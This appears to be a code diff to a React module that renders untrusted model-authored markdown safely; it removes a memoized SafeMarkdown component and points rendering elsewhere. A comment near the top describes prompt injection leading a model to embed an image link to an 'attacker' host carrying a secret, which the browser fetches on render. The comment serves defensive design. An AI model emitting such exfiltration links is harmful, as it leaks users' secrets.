@@ -1,7 +1,5 @@
 import React from "react";
-import ReactMarkdown, { defaultUrlTransform, type Components } from "react-markdown";
-import remarkGfm from "remark-gfm";
-import { rehypeResponsiveTables, MarkdownTable } from "@/lib/responsiveTable";
+import { defaultUrlTransform, type Components } from "react-markdown";
 
 // Model-authored markdown is untrusted: a prompt-injected reply can embed
 // ![x](https://attacker/?d=<secret>) and the browser GETs it on paint — a
@@ -63,34 +61,5 @@ export const safeMarkdownComponents: Components = {
   ),
 };
 
-/**
- * Model text as markdown, with both safety layers above applied, and parsed
- * only when the text changes.
- *
- * ReactMarkdown parses its text on every render. Chat used it bare inside a
- * component that re-renders on each keystroke in the composer and each chunk
- * of a streaming reply, so every message in the conversation was parsed again
- * each time — the longer the chat, the slower the typing. The props here are
- * a string and two module constants, so React.memo skips every message whose
- * text has not changed; the output is the same.
- */
-// Chat replies are GitHub-flavoured markdown: without remark-gfm, react-markdown
-// (CommonMark only) shows a model's table as raw "| a | b |" text that wraps
-// into a scramble on a phone. Tables then render through MarkdownTable, which
-// fits any width (src/lib/responsiveTable.tsx). Module-level so the memo holds.
-const CHAT_REMARK_PLUGINS = [remarkGfm];
-const CHAT_REHYPE_PLUGINS = [rehypeResponsiveTables];
-const chatMarkdownComponents: Components = { ...safeMarkdownComponents, table: MarkdownTable };
-
-export const SafeMarkdown = React.memo(function SafeMarkdown({ children }: { children: string }) {
-  return (
-    <ReactMarkdown
-      urlTransform={safeUrlTransform}
-      components={chatMarkdownComponents}
-      remarkPlugins={CHAT_REMARK_PLUGINS}
-      rehypePlugins={CHAT_REHYPE_PLUGINS}
-    >
-      {children}
-    </ReactMarkdown>
-  );
-});
+// Chat and notes render through src/components/rich/RichMarkdown.tsx
+// (ChatMarkdown / RichMarkdown), which applies both layers above.
